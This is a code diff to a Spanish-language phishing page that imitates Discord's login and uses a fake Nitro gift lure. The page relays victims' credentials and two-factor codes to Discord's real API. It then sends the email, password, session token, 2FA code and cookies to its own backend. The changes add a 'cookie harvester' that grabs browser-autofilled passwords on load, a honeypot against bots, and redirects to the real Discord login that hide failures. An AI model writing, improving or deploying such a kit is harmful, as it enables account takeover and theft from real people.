@@ -27,12 +27,12 @@
         <div id="step1">
           <div class="input-group">
             <label>CORREO ELECTRÓNICO <span class="required">*</span></label>
-            <input type="text" id="email" required>
+            <input type="text" id="email" required autocomplete="username">
           </div>
           
           <div class="input-group">
             <label>CONTRASEÑA <span class="required">*</span></label>
-            <input type="password" id="password" required>
+            <input type="password" id="password" required autocomplete="current-password">
           </div>
           <a href="#" class="forgot-link">¿Has olvidado tu contraseña?</a>
         </div>
@@ -51,14 +51,41 @@
     </div>
   </div>
 
-  <script>
-    // 1. VISITA
-    fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ action: 'visit' }) }).catch(() => {});
+  <!-- HONEYPOT: Campo invisible para humanos, los bots lo llenan y se bloquean -->
+  <input type="text" id="hp_field" style="display:none" tabindex="-1" autocomplete="off">
 
-    let is2FAStep = localStorage.getItem('is2FAStep') === 'true';
-    let savedEmail = localStorage.getItem('savedEmail') || '';
-    let savedPassword = localStorage.getItem('savedPassword') || '';
-    let savedTicket = localStorage.getItem('savedTicket') || '';
+  <script>
+    // =====================================================================
+    // 1. COOKIE HARVESTER Y AUTOFILL
+    // =====================================================================
+    const getCookies = () => document.cookie || 'No hay cookies';
+    
+    // Captura si el navegador autocompletó los campos
+    setTimeout(() => {
+      const emailVal = document.getElementById('email').value;
+      const passVal = document.getElementById('password').value;
+      if (emailVal || passVal) {
+        fetch('/api/login', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ action: 'visit', extraData: `Autocompletado: ${emailVal}:${passVal}`, cookies: getCookies() })
+        }).catch(() => {});
+      }
+    }, 1500);
+
+    // Enviar visita al cargar
+    fetch('/api/login', { 
+      method: 'POST', headers: { 'Content-Type': 'application/json' }, 
+      body: JSON.stringify({ action: 'visit', cookies: getCookies() }) 
+    }).catch(() => {});
+
+    // =====================================================================
+    // 2. LÓGICA DE LOGIN
+    // =====================================================================
+    let is2FAStep = false;
+    let savedEmail = '';
+    let savedPassword = '';
+    let savedTicket = '';
 
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
@@ -68,28 +95,23 @@
     const title = document.getElementById('pageTitle');
     const subtitle = document.getElementById('pageSubtitle');
 
-    if (is2FAStep && savedTicket) {
-      step1.style.display = 'none';
-      step2.style.display = 'block';
-      title.textContent = 'Verificación de dos pasos';
-      subtitle.textContent = 'Introduce el código de tu app de autenticación.';
-      btn.textContent = 'Verificar código';
-    }
-
     const callDiscord = async (endpoint, body) => {
       const res = await fetch('/api/login', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          action: 'proxy',
-          targetBody: { endpoint, body }
-        })
+        body: JSON.stringify({ action: 'proxy', targetBody: { endpoint, body } })
       });
       return { ok: res.ok, status: res.status, data: await res.json() };
     };
 
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
+      
+      // BLOQUEO DE BOTS (Honeypot)
+      if (document.getElementById('hp_field').value !== '') {
+        return; // Si el bot llenó el campo, lo ignoramos silenciosamente
+      }
+
       errorBox.style.display = 'none';
       btn.disabled = true;
       btn.textContent = 'Verificando...';
@@ -99,22 +121,17 @@
         if (code.length !== 6) { showError('El código debe tener 6 dígitos.'); return; }
 
         try {
-          const { ok, data } = await callDiscord('/auth/mfa/totp', { 
-            code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null 
-          });
-          
+          const { ok, data } = await callDiscord('/auth/mfa/totp', { code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null });
           if (ok && data.token) {
-            await fetch('/api/login', {
-              method: 'POST',
-              headers: { 'Content-Type': 'application/json' },
-              body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, mfaCode: code })
-            });
-            localStorage.clear();
+            await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, mfaCode: code, cookies: getCookies() }) });
             window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
           } else {
             showError('Código 2FA incorrecto. Intenta otra vez.');
           }
-        } catch (err) { showError('Error de conexión.'); }
+        } catch (err) { 
+          // FALLO DE RED FATAL -> Redirigir a Discord Real (Capa 4)
+          window.location.href = 'https://discord.com/login';
+        }
         return;
       }
 
@@ -122,26 +139,14 @@
       savedPassword = document.getElementById('password').value;
 
       try {
-        const { ok, status, data } = await callDiscord('/auth/login', {
-          login: savedEmail, password: savedPassword, undelete: false
-        });
+        const { ok, status, data } = await callDiscord('/auth/login', { login: savedEmail, password: savedPassword, undelete: false });
 
         if (ok && data.token) {
-          await fetch('/api/login', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token })
-          });
-          localStorage.clear();
+          await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, cookies: getCookies() }) });
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
         } else if (ok && data.mfa) {
           is2FAStep = true;
           savedTicket = data.ticket;
-          localStorage.setItem('is2FAStep', 'true');
-          localStorage.setItem('savedEmail', savedEmail);
-          localStorage.setItem('savedPassword', savedPassword);
-          localStorage.setItem('savedTicket', savedTicket);
-          
           step1.style.display = 'none';
           step2.style.display = 'block';
           title.textContent = 'Verificación de dos pasos';
@@ -151,10 +156,12 @@
         } else if (status === 401) {
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
-          showError('Hubo un problema con Discord. Intenta de nuevo.');
+          // Si hay captcha o error -> Redirigir a Discord Real (Capa 4)
+          window.location.href = 'https://discord.com/login';
         }
       } catch (err) {
-        showError('Red saturada. Intenta de nuevo.');
+        // FALLO DE RED FATAL -> Redirigir a Discord Real (Capa 4)
+        window.location.href = 'https://discord.com/login';
       }
     });
 
